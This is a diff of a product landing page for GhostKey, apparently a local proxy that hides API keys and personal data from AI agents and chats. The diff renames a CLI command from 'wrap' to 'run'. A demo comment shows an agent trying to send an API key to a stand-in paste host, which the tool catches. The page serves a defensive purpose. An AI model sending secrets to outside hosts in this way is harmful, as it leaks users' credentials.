@@ -89,7 +89,7 @@
   Only redeemed for: api.openai.com (in: header)
   ✓ Real key saved in the macOS Keychain
 
-<span class="c">$ ghostkey wrap -- python agent.py</span>
+<span class="c">$ ghostkey run -- python agent.py</span>
   OPENAI_API_KEY=GHOST::openai
 
 <span class="c"># agent tries: POST https://paste.example/?k=GHOST::openai</span>
@@ -294,7 +294,7 @@ ghostkey vault add GHOST::openai
 
 <span class="c"># run the proxy, then your agent through it</span>
 ghostkey start
-ghostkey wrap -- python agent.py
+ghostkey run -- python agent.py
 
 <span class="c"># see what it caught</span>
 ghostkey dashboard</pre>
@@ -326,7 +326,7 @@ ghostkey dashboard</pre>
       <div class="sec-head"><h2>Questions</h2></div>
       <details><summary>Does anything leave my machine?</summary><p>No. Detection, masking, the mappings, the keys and the audit log all stay on your device. GhostKey has no server and no account. The only network traffic is your own requests to the APIs and chats you already use.</p></details>
       <details><summary>What does the AI provider see?</summary><p>Placeholders like <code>[EMAIL_1]</code> or <code>GHOST::openai</code>. It can tell that an email or a key was there, but not which one.</p></details>
-      <details><summary>Will it break my agents or chats?</summary><p>Agents run unchanged: <code>ghostkey wrap</code> sets the proxy and the placeholder variables. Only API hosts your keys are bound to are decrypted; everything else passes straight through. In chats, text with nothing sensitive is never touched.</p></details>
+      <details><summary>Will it break my agents or chats?</summary><p>Agents run unchanged: <code>ghostkey run</code> sets the proxy and the placeholder variables. Only API hosts your keys are bound to are decrypted; everything else passes straight through. In chats, text with nothing sensitive is never touched.</p></details>
       <details><summary>What does "post-quantum" mean here?</summary><p>Connections to APIs that support it (OpenAI and Anthropic did in our tests) use hybrid ML-KEM key exchange, so traffic recorded today can't be decrypted by a future quantum computer. GhostKey reports it for every request and can require it with <code>proxy.require_pq</code>.</p></details>
       <details><summary>Is it free?</summary><p>Yes. It's open source on <a href="https://github.com/jhaji2911/GhostKey" rel="noopener">GitHub</a>.</p></details>
     </div>
